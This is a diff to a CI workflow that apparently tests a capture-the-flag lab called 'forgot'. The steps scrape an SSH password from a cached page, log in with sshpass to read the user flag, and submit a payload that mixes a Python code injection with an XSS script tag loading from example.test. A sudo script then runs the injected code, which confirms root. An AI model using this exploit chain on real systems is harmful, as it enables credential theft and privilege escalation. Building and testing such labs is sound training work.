@@ -111,7 +111,7 @@ jobs:
           curl -fsS -H 'Host: forgot.trytopwn.test' -H "Cookie: session=$admin_cookie" \
             http://127.0.0.1:18080/admin_tickets -o /tmp/forgot-admin-tickets.html
           grep -q 'Infrastructure access review' /tmp/forgot-admin-tickets.html
-      - name: Verify recovered SSH credential and User Flag
+      - name: Verify recovered SSH credential, User Flag and privileged review
         run: |
           set -euo pipefail
           diego_password="$(python3 -c 'import re; s=open("/tmp/forgot-cache-body").read(); m=re.search(r"diego / ([^< ]+)", s); print(m.group(1).rstrip(".") if m else "")')"
@@ -123,6 +123,22 @@ jobs:
             -o UserKnownHostsFile=/dev/null \
             diego@127.0.0.1 'cat /home/diego/user.txt' > /tmp/forgot-user-flag
           python3 -c 's=open("/tmp/forgot-user-flag").read().strip(); assert s.startswith("TTP{") and s.endswith("}")'
+          root_probe="$(cat <<'PAYLOAD'
+          hello=print('TTP_ROOT_CONTEXT '+open('/proc/self/status').read().split('Uid:')[1].splitlines()[0])#<script src='http://example.test/xss.js'></script>
+          PAYLOAD
+          )"
+          curl -fsS -b /tmp/forgot-cookies.txt -c /tmp/forgot-cookies.txt \
+            -H 'Host: forgot.trytopwn.test' \
+            --data-urlencode 'issue=Support portal question' \
+            --data-urlencode 'link=http://forgot.trytopwn.test/help' \
+            --data-urlencode "reason=$root_probe" \
+            -L http://127.0.0.1:18080/escalate -o /tmp/forgot-root-review-submit.html
+          grep -qi 'queued for administrator review' /tmp/forgot-root-review-submit.html
+          sshpass -p "$diego_password" ssh -p 12222 \
+            -o StrictHostKeyChecking=no \
+            -o UserKnownHostsFile=/dev/null \
+            diego@127.0.0.1 'sudo -n /opt/security/ml_security.py' > /tmp/forgot-root-review.log
+          grep -Eq 'TTP_ROOT_CONTEXT[[:space:]]+0[[:space:]]+0[[:space:]]+0[[:space:]]+0' /tmp/forgot-root-review.log
       - name: Verify Host-header reset visitor and token callback
         run: |
           set -euo pipefail
